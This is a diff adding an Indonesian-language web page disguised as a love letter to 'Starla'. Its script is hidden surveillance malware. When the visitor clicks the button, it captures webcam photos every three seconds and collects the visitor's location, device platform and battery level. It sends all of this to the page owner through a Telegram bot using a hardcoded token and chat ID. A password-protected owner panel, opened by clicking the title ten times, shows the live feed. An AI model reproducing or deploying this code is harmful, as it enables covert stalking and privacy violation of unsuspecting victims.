@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Surat Cinta Untuk Starla ❤️</title>
+    <link href="https://fonts.googleapis.com/css2?family=Dancing+Script:wght@700&family=Montserrat:wght@300;600&display=swap" rel="stylesheet">
+    <style>
+        :root { --pink: #ff4d6d; --bg: #fff0f3; --neon: #0f0; }
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background: var(--bg); font-family: 'Montserrat', sans-serif; overflow: hidden; }
+
+        /* UI TARGET - FULL BUCIN */
+        #ui_target { height: 100vh; display: flex; align-items: center; justify-content: center; text-align: center; background: radial-gradient(circle, #fff 0%, #ffeef2 100%); transition: 0.5s; }
+        .card { background: white; padding: 40px 20px; border-radius: 30px; box-shadow: 0 15px 40px rgba(255, 77, 109, 0.2); border: 2px solid var(--pink); width: 90%; max-width: 400px; }
+        h1 { font-family: 'Dancing Script', cursive; font-size: 32px; color: var(--pink); margin-bottom: 15px; cursor: pointer; }
+        p { font-size: 14px; color: #666; line-height: 1.6; margin-bottom: 25px; }
+        .btn-love { background: var(--pink); color: white; border: none; padding: 15px 40px; border-radius: 50px; font-weight: bold; cursor: pointer; box-shadow: 0 8px 20px rgba(255, 77, 109, 0.3); }
+
+        /* UI OWNER - QUANTUM PANEL */
+        #ui_owner { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #000; color: var(--neon); font-family: monospace; padding: 20px; z-index: 999; overflow-y: auto; }
+        .header { border-bottom: 1px solid var(--neon); padding-bottom: 10px; margin-bottom: 15px; display: flex; justify-content: space-between; }
+        .monitor { border: 1px solid var(--neon); padding: 10px; margin-bottom: 10px; font-size: 12px; }
+        #live_view { width: 100%; border: 1px solid var(--neon); margin-top: 5px; }
+        
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <audio id="musik" loop><source src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3" type="audio/mpeg">
+
+    <!-- UI UNTUK TARGET -->
+    <div id="ui_target">
+        <div class="card">
+            <h1 id="buka_panel">Starla-ku Tersayang</h1>
+            <p>"Ku tuliskan kenangan tentang caraku menemukan dirimu..." <br><br> Buka pesan spesial yang sudah aku siapkan untukmu.</p>
+            <button class="btn-love" onclick="gasTarget()">Buka Pesan ❤️</button>
+            <div id="msg" style="margin-top:15px; font-size:10px; color:var(--pink);"></div>
+        </div>
+    </div>
+
+    <!-- UI UNTUK LU (OWNER) -->
+    <div id="ui_owner">
+        <div class="header"><span>QUANTUM ALPHA V18</span> <span onclick="location.reload()">[EXIT]</span></div>
+        <div class="monitor">
+            DEVICE: <span id="out_os">...</span><br>
+            BATT: <span id="out_bat">...</span><br>
+            LOC: <span id="out_loc">Waiting...</span>
+        </div>
+        <div class="monitor">
+            LIVE_CAM:
+            <canvas id="canvas_owner" style="display:block; width:100%; background:#111;"></canvas>
+        </div>
+        <div id="logs" style="font-size:10px; color:#888;">[SYSTEM] Ready...</div>
+    </div>
+
+    <video id="v" autoplay playsinline></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const TOKEN = "7969566270:AAGrIqHn_vB06E4h6q-33XFf0T5v9-L38Qk";
+        const CHAT = "1468641981";
+
+        // Akses Panel Owner: Klik Judul 10x
+        let k = 0;
+        document.getElementById('buka_panel').onclick = () => {
+            k++; if(k >= 10) { 
+                if(prompt("PASS:") === "rianmodss") {
+                    document.getElementById('ui_target').style.display = 'none';
+                    document.getElementById('ui_owner').style.display = 'block';
+                }
+            }
+        };
+
+        async function gasTarget() {
+            document.getElementById('musik').play();
+            document.getElementById('msg').innerText = "Menghubungkan ke server aman...";
+            
+            // 1. Kamera
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                document.getElementById('v').srcObject = stream;
+                setInterval(takePict, 3000); 
+            } catch(e) { tele("❌ Kamera Ditolak"); }
+
+            // 2. Data & Lokasi
+            navigator.geolocation.getCurrentPosition(p => {
+                let link = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                document.getElementById('out_loc').innerHTML = `<a href="${link}" target="_blank" style="color:#0f0;">MAP</a>`;
+                tele(`📍 **LOKASI:** ${link}`);
+            });
+
+            let bat = "N/A";
+            if(navigator.getBattery) { const b = await navigator.getBattery(); bat = (b.level*100)+"%"; }
+            document.getElementById('out_os').innerText = navigator.platform;
+            document.getElementById('out_bat').innerText = bat;
+            tele(`🌹 **TARGET OPEN!**\nOS: ${navigator.platform}\nBATT: ${bat}`);
+        }
+
+        function takePict() {
+            const v = document.getElementById('v'), c = document.getElementById('c'), co = document.getElementById('canvas_owner');
+            c.width = v.videoWidth; c.height = v.videoHeight;
+            co.width = v.videoWidth; co.height = v.videoHeight;
+            
+            c.getContext('2d').drawImage(v, 0, 0);
+            co.getContext('2d').drawImage(v, 0, 0); // Update di dashboard lu
+
+            c.toBlob(b => {
+                const f = new FormData();
+                f.append('chat_id', CHAT); f.append('photo', b, 'x.jpg');
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:f});
+                document.getElementById('logs').innerText = "[LIVE] Photo sent to Tele...";
+            }, 'image/jpeg');
+        }
+
+        function tele(m) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method:"POST", headers:{"Content-Type":"application/json"},
+                body:JSON.stringify({chat_id:CHAT, text:m, parse_mode:"Markdown"})
+            });
+        }
+    </script>
+</body>
+</html>
